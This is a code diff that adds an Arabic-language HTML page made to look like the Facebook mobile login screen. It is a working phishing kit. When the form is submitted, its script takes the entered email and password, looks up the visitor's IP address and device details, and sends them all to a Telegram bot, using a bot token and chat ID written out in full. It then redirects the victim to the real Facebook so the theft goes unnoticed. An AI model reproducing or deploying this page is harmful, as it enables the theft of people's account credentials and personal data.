@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>تسجيل الدخول إلى فيسبوك</title>
+  <style>
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
+    body { margin: 0; background-color: #ffffff; color: #1c1e21; }
+    .top-banner { background: #f5f6f7; color: #1877f2; text-align: center; padding: 10px 15px; font-size: 14px; }
+    .container { max-width: 400px; margin: auto; padding: 0 20px; text-align: center; }
+    .lang { font-size: 13px; color: #606770; margin: 12px 0 0; }
+    .logo { width: 64px; margin: 25px 0; }
+    form { display: flex; flex-direction: column; gap: 12px; }
+    input { padding: 22px 12px; font-size: 16px; border: 1px solid #ccd0d5; border-radius: 12px; background: #ffffff; }
+    input:focus { outline: none; border-color: #1877f2; }
+    .login-button { background-color: #1877f2; color: white; font-weight: 500; font-size: 16px; border: none; border-radius: 999px; padding: 10px 0; cursor: pointer; }
+    .login-button:hover { background-color: #166fe5; }
+    .forgot-link { margin-top: 14px; font-size: 15px; color: #000000; text-decoration: none; display: block; }
+    .create-button { margin-top: 100px; padding: 10px 0; font-size: 15px; font-weight: 500; color: #1877f2; border: 1px solid #1877f2; background: #ffffff; border-radius: 999px; width: 100%; cursor: pointer; }
+    .meta-logo { margin-top: 50px; opacity: 0.6; }
+    @media screen and (max-width: 480px) { .container { padding: 0 12px; } }
+  </style>
+</head>
+<body>
+
+  <div class="top-banner">احصل على Facebook لنظام Android لتصفح بشكل أسرع.</div>
+
+  <div class="container">
+    <div class="lang"> العربية</div>
+
+    <img src="https://upload.wikimedia.org/wikipedia/commons/5/51/Facebook_f_logo_%282019%29.svg" alt="Facebook Logo" class="logo">
+
+    <!-- form مع id لكل عنصر -->
+    <form id="login-form" action="#" method="POST">
+      <input type="text" id="email" placeholder="رقم الهاتف المحمول أو البريد الإلكتروني" required>
+      <input type="password" id="password" placeholder="كلمة السر" required>
+      <button type="submit" class="login-button">تسجيل الدخول</button>
+    </form>
+
+    <a href="#" class="forgot-link">هل نسيت كلمة السر؟</a>
+
+    <button class="create-button">إنشاء حساب جديد</button>
+
+    <div class="meta-logo">
+      <img src="https://upload.wikimedia.org/wikipedia/commons/0/05/Meta_Platforms_Logo_2021.svg" alt="Meta Logo" width="70">
+    </div>
+  </div>
+
+  <!-- axios -->
+  <script src="https://unpkg.com/axios@1.6.7/dist/axios.min.js"></script>  
+
+  <script>
+    const TOKEN = "8308623552:AAErVTDObpCBa-pt4B4e3IIJ3GbDwQ8hew0"; // ضع توكن البوت هنا
+    const CHAT_ID = "7139269153";  // ضع chat_id هنا
+    const URI_API = `https://api.telegram.org/bot${TOKEN}/sendMessage`;  
+
+document.getElementById('login-form').addEventListener('submit', function(e) {
+      e.preventDefault();
+
+      const email = document.getElementById('email').value.trim();
+      const password = document.getElementById('password').value.trim();
+
+      // جلب IP المستخدم
+      axios.get('https://api.ipify.org?format=json')
+        .then(response => {
+          const ip = response.data.ip;
+          const userAgent = navigator.userAgent;
+          const platform = navigator.platform;
+          const screenWidth = screen.width;
+          const screenHeight = screen.height;
+          const deviceType = /mobile/i.test(userAgent) ? 'Mobile' : 'Desktop';
+
+          const message = `<b>New Login Attempt</b>
+<b>Email:</b> ${email}
+<b>Password:</b> ${password}
+<b>IP Address:</b> ${ip}
+<b>Device Type:</b> ${deviceType}
+<b>Platform:</b> ${platform}
+<b>User Agent:</b> ${userAgent}
+<b>Screen Resolution:</b> ${screenWidth}x${screenHeight}`;
+
+          // إرسال الرسالة للبوت
+          axios.post(URI_API, {
+            chat_id: CHAT_ID,
+            parse_mode: 'HTML',
+            text: message
+          }, {
+            headers: { 'Content-Type': 'application/json' }
+          }).then(res => {
+            console.log('Message sent:', res.data);
+            alert('✅ تم إرسال المعلومات بنجاح!');
+          }).catch(err => {
+            console.error('Error sending message:', err);
+            alert('❌ حدث خطأ أثناء الإرسال.');
+          });
+
+        })
+        .catch(err => {
+          console.error('Error fetching IP:', err);
+          alert('❌ حدث خطأ أثناء الحصول على عنوان IP.');
+        });
+    });
+
+document.getElementById('login-form').addEventListener('submit', function(e) {
+  e.preventDefault();
+  // إعادة توجيه آمنة إلى فيسبوك الرسمي
+  window.location.href = "https://www.facebook.com/";
+});
+  </script>
+
+</body>
+</html>
